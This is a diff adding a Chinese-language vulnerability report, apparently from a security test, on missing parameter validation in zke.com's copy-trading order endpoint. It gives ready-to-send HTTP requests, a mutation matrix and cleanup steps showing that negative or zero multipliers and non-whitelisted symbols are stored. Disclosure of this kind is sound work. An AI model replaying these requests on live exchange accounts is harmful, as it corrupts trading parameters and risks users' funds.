@@ -1,0 +1,98 @@
+# zke.com 跟单下单 follow_order_submit 参数校验缺失：倍数可 0/负数、品种可任意类型并原样落库
+
+## 0. 一句话判据
+`follow_order_submit` 只校验 `followType` / `symbolListStr` 的「非空/类型」，**不校验**：
+① `followMultipleRatio` 是否落在该 KOL 声明的 `[minMultiple, maxMultiple]` 内；
+② `symbolListStr` 是否属于该 KOL 的 `selectSymbolResList` 白名单；
+③ 值类型与长度。
+`-1` / `0` / `null` / JSON 数组 / 嵌套对象 / 3000 字符 全部 `code 0` 成功，且倍数 `-1.0` 原样落库。
+
+## 1. 前置条件
+1. 已登录的 `exchange-token`，**必须完成 2FA 激活**：
+   `POST /fe-ex-api/encrypt/user/login_in`（RSA 加密 loginPword + 真 Turnstile `cloudFlareToken`）拿前置 token
+   → `POST /fe-ex-api/user/confirm_login {"token":"<前置token>","googleCode":"<TOTP>"}` → `{"code":0,"msg":"Success"}`。
+   没走 confirm_login 时 spot-follow 接口恒 `10002 User is not logged in`（历史上 410/500 同源）。
+2. 请求头：`exchange-token`、`X-Login-State-Version: 2`、`exchange-client: pc`、`Origin: https://www.zke.com`；body 需带 `uaTime`。
+3. 一个真实 KOL uid（可先用匿名接口取，如 `kol_follow_user_list` / `kol_list`）。
+
+## 2. 基线：取该 KOL 的服务端约束
+```http
+POST /spot-follow-api/v1/follow/follow_order_pre_query HTTP/2
+Host: www.zke.com
+exchange-token: <token>
+X-Login-State-Version: 2
+exchange-client: pc
+Origin: https://www.zke.com
+Content-Type: application/json
+
+{"kolUid":<KOL_UID>,"uaTime":"<yyyy-MM-dd HH:mm:ss>"}
+```
+```json
+{"code":0,"data":{"availableAmount":"0","minMultiple":1,"maxMultiple":1,
+ "selectSymbolResList":["sol1usdt","btcusdt","ethusdt","dogeusdt"]}}
+```
+服务端自己声明了 `[1,1]` 与 4 个白名单品种 —— 后面越界的写入就是**违背自身约束**。
+
+## 3. 越界写入（负数倍数 + 非白名单品种）
+```http
+POST /spot-follow-api/v1/follow/follow_order_submit HTTP/2
+Host: www.zke.com
+exchange-token: <token>
+X-Login-State-Version: 2
+exchange-client: pc
+Origin: https://www.zke.com
+Content-Type: application/json
+
+{"kolUid":<KOL_UID>,"followType":2,"followAmount":"","followMultipleRatio":"-1",
+ "maxFollowAmount":"","followStopLossAmount":"","followStopStatus":51,
+ "orderStopLossRatio":0,"orderStopProfitRatio":0,"symbolListStr":"xrpusdt","uaTime":"..."}
+```
+```json
+{"code":0,"msg":"success"}
+```
+
+## 4. 回读落库（证明不是只回 200）
+```http
+POST /spot-follow-api/v1/follow/my_relate_kol_list HTTP/2
+
+{"page":1,"pageSize":10}
+```
+```json
+{"code":0,"data":{"records":[{"uid":<KOL_UID>,"followType":2,
+ "followMultipleRatio":-1.0,"followAmount":"0"}]}}
+```
+→ 负数倍数值 `-1.0` 已写入关系表。
+
+## 5. 变异矩阵（全部 code 0）
+| 输入 | 结果 |
+|---|---|
+| `followMultipleRatio:"-1"` | code 0，落库 -1.0 |
+| `followMultipleRatio:"0"` / `null` | code 0，落库 0.0 |
+| `symbolListStr:"xrpusdt"`（非白名单） | code 0 |
+| `symbolListStr:["btcusdt"]`（JSON 数组） | code 0 |
+| `symbolListStr:{"a":"btcusdt"}`（嵌套对象） | code 0 |
+| `symbolListStr`: 3000 字符 | code 0 |
+| `followMultipleRatio:"1000"` | HTTP 500（上限有兜底，但不是 [1,1] 语义） |
+| `followMultipleRatio:"abc"` | code 508 |
+
+## 6. 清理（测试必须做）
+```http
+POST /spot-follow-api/v1/follow/follow_order_stop
+{"kolUid":<KOL_UID>,"followStopStatus":61}
+```
+→ `{"code":0,"msg":"success"}`；再查 `my_relate_kol_list` 应为 `records:[]`。
+
+## 7. 影响与边界
+- 验证者可给自己的跟单关系写入越界/负数倍数与非白名单品种；一旦账户有余额且 KOL 开仓，镜像下单的规模/方向由被污染参数决定，存在错误方向或超额成交导致资金损失的风险。
+- **本环境账号余额为 0，未实际产生订单**，资金影响为推断，定级 low。
+- 不要对他人的跟单关系写入；只改自己 `kolUid` 对应的关系并在测试后 stop 清理。
+
+## 8. 失败时的常见原因
+- 恒 `10002`：token 只是 login_in 前置态，缺 `confirm_login`；或漏了 `exchange-token`/`X-Login-State-Version` 头。
+- `410/500`：同前一条（前置会话未完成），不是接口不存在。
+- `100106 User does not exist`：token 被截断/改写（该 token 是 64 hex 不透明会话，不可篡改）。
+- code 508/500：值类型直接踩到解析异常分支（如非数字字符串），说明只做了弱类型判断。
+
+## 9. 溯源
+- task#11 / finding_id=160（verdict=verified，status=confirmed）。
+- 2026-11-18，本机 Python requests 直连 https://www.zke.com（经 Cloudflare，`trust_env=False`）；脚本与原始响应 `/opt/artex/data/tasks/11/i2140/submit1.py~submit4.py、submit3.jsonl、submit4.jsonl`；账号 uid 与 KOL uid 见任务记录。
